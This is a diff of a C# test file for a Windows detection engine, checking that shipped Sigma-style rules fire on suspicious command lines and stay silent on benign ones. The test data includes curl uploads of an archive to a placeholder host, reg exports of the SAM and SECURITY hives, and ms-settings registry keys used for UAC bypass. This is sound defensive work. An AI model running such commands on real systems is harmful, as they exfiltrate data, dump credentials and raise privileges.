@@ -20,8 +20,9 @@ public sealed class ShippedRulePackTests(ITestOutputHelper output)
     private static readonly string Shipped = Path.Combine(AppContext.BaseDirectory, "Rules");
     private static readonly Lazy<DetectionEngine> Engine = new(() => DetectionEngine.Load(Shipped));
 
-    /// <summary>Rules for which the application's ATT&amp;CK catalogue (ItemMeaning) has no entry for the technique (T1552, T1056): no number rather than a wrong one.</summary>
-    private static readonly string[] WithoutTechnique = ["win_gpp_cpassword_search.yml", "win_findstr_password_files.yml", "ps_keylogger_apis.yml"];
+    /// <summary>Techniques a shipped rule names for which the application's ATT&amp;CK catalogue (ItemMeaning, LogAnalyzer.Core) has no entry yet.
+    /// Only these exact ids are let through; remove the id once the catalogue describes it.</summary>
+    private static readonly string[] NotYetInCatalogue = ["T1016.002"];
 
     // ------------------------------------------------------------------ events
 
@@ -56,7 +57,8 @@ public sealed class ShippedRulePackTests(ITestOutputHelper output)
 
     private const string Web = @"C:\Windows\System32\inetsrv\w3wp.exe", Sql = @"C:\Program Files\Microsoft SQL Server\MSSQL\Binn\sqlservr.exe";
     private const string Word = @"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE", Reader = @"C:\Program Files\Adobe\Acrobat DC\Acrobat\Acrobat.exe";
-    private const string Keys = @"HKU\S-x\Software\Classes\ms-settings\shell\open\command";
+    // as Sysmon writes a per-user class key (the SID is a made-up placeholder)
+    private const string Keys = @"HKU\S-1-5-21-0-0-0-1001_Classes\ms-settings\shell\open\command";
 
     private static readonly Case[] Cases =
     [
@@ -127,7 +129,7 @@ public sealed class ShippedRulePackTests(ITestOutputHelper output)
             [P(@"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe", @"InstallUtil /logfile= /U C:\Users\user\AppData\Local\Temp\a.dll")],
             [P("InstallUtil.exe", @"InstallUtil.exe ""C:\Program Files\App\Service.exe"""), P("InstallUtil.exe", @"InstallUtil /LogFile=C:\Temp\i.log C:\App\Service.exe")]),
         C("win_regasm_regsvcs_user_folder",
-            [P("RegAsm.exe", @"RegAsm.exe /U ""C:\Users\Public\my lib.dll"""), P("RegSvcs.exe", @"regsvcs %TEMP%\a.dll")],
+            [P("RegAsm.exe", @"RegAsm.exe /U ""C:\Users\Public\my lib.dll"""), P("RegSvcs.exe", @"regsvcs C:\Users\user\AppData\Local\Temp\a.dll")],
             [P("RegAsm.exe", @"RegAsm.exe ""C:\Program Files\App\x.dll"" /codebase"), P("RegSvcs.exe", "regsvcs.exe /?")]),
         C("win_indirect_launcher",
             [P("forfiles.exe", @"forfiles /p C:\Windows /m notepad.exe /c ""powershell -c x"""), P("pcalua.exe", "pcalua.exe -a calc.exe")],
@@ -145,13 +147,13 @@ public sealed class ShippedRulePackTests(ITestOutputHelper output)
             [P("cmd.exe", "cmd /c whoami", Word)],
             [P("cmd.exe", "cmd /c dir", "explorer.exe"), P("msedge.exe", "msedge.exe https://example.invalid", Word)]),
         C("win_script_host_download_temp",
-            [P("wscript.exe", @"wscript.exe ""C:\Users\user\Downloads\factura.js"""), P("cscript.exe", @"cscript //nologo %TEMP%\a.vbs")],
+            [P("wscript.exe", @"wscript.exe ""C:\Users\user\Downloads\factura.js"""), P("cscript.exe", @"cscript //nologo C:\Users\user\AppData\Local\Temp\a.vbs")],
             [P("cscript.exe", @"cscript //nologo C:\Windows\System32\slmgr.vbs /dli"), P("wscript.exe", @"wscript C:\Scripts\logon.vbs")]),
         C("win_uac_shell_open_keys",
             [P("reg.exe", @"reg add HKCU\Software\Classes\ms-settings\shell\open\command /d x /f"), P("reg.exe", @"reg add HKCU\Software\Classes\mscfile\shell\open\command /ve"),
              RegSet(Keys + @"\DelegateExecute"), Ps(@"New-Item 'HKCU:\Software\Classes\ms-settings\Shell\Open\command' -Force")],
             [P("reg.exe", @"reg add HKCU\Software\Classes\txtfile\shell\open\command /ve"), P("control.exe", "control ms-settings:"),
-             RegSet(@"HKU\S-x\Software\Classes\Applications\a.exe\shell\open\command"), RegSet(@"HKLM\SOFTWARE\Classes\mscfile\DefaultIcon"),
+             RegSet(@"HKU\S-1-5-21-0-0-0-1001_Classes\Applications\a.exe\shell\open\command\(Default)"), RegSet(@"HKLM\SOFTWARE\Classes\mscfile\DefaultIcon"),
              Ps("Start-Process ms-settings:display"), Ps(@"Get-Item 'HKCU:\Software\Classes\ms-settings\shell\open\command'"),
              P("reg.exe", @"reg query HKCU\Software\Classes\mscfile\shell\open\command"), RegSet(@"HKLM\SOFTWARE\Classes\mscfile\shell\open\command\(Default)")]),
         C("win_uac_autoelevated_child",
@@ -295,9 +297,8 @@ public sealed class ShippedRulePackTests(ITestOutputHelper output)
 
     private static void AssertTechniques(string file, List<string> ids)
     {
-        if (WithoutTechnique.Contains(file)) { Assert.Empty(ids); return; }
         Assert.NotEmpty(ids);
-        foreach (var id in ids)
+        foreach (var id in ids.Except(NotYetInCatalogue))
         {
             var text = ItemMeaning.Technique(id);
             Assert.False(text.Contains("nu are încă o descriere") || text.Contains("(o variantă a ei)"), $"{file}: {id} is not in the application's ATT&CK catalogue");
@@ -519,6 +520,28 @@ public sealed class ShippedRulePackTests(ITestOutputHelper output)
         foreach (var r in Engine.Value.Rules)
             Assert.False(results.Any(w => r.Title.StartsWith(w, StringComparison.OrdinalIgnoreCase) || (char.IsLower(w[0]) && r.Title.Contains(w))), r.Title);
     }
+
+    [Theory]
+    [InlineData("win_curl_upload.yml", "curl.exe", "curl -sT a.zip https://example.invalid/u", true)]
+    [InlineData("win_curl_upload.yml", "curl.exe", "curl -sF file=@a.zip https://example.invalid/u", true)]
+    [InlineData("win_curl_upload.yml", "curl.exe", "curl -sSfT a.zip https://example.invalid/u", true)]
+    [InlineData("win_curl_upload.yml", "curl.exe", "curl -st TTYPE=vt100 telnet://h", false)]
+    [InlineData("win_curl_upload.yml", "curl.exe", "curl -sf https://example.invalid/a", false)]
+    [InlineData("win_reg_save_sam_security.yml", "reg.exe", "reg export HKLM\\SAM s.reg /y", true)]
+    [InlineData("win_reg_save_sam_security.yml", "reg.exe", "REG EXPORT \"HKEY_LOCAL_MACHINE\\SECURITY\" s.reg", true)]
+    [InlineData("win_reg_save_sam_security.yml", "reg.exe", "reg export HKLM\\SOFTWARE s.reg", false)]
+    public void Upload_and_export_forms_that_were_missed(string file, string image, string line, bool fires) =>
+        Assert.True(fires ? Fires(file, image, line, "explorer.exe") : Silent(file, image, line, "explorer.exe"), line);
+
+    [Theory]
+    [InlineData("win_netsh_wlan_key_clear.yml", "T1016.002")]
+    [InlineData("win_sqlserver_starts_shell.yml", "T1059.003")]
+    [InlineData("win_reg_save_sam_security.yml", "T1003.002")]
+    [InlineData("win_findstr_password_files.yml", "T1552.001")]
+    [InlineData("win_gpp_cpassword_search.yml", "T1552.006")]
+    [InlineData("ps_keylogger_apis.yml", "T1056.001")]
+    public void A_rule_names_its_technique(string file, string technique) =>
+        Assert.All(SigmaRules().Where(r => Path.GetFileName(r.Identity.Source) == file), r => Assert.Equal(technique, r.Identity.MitreTechniqueId));
 
     [Fact]
     public void Every_shipped_expression_finishes_on_a_32_KB_command_line()
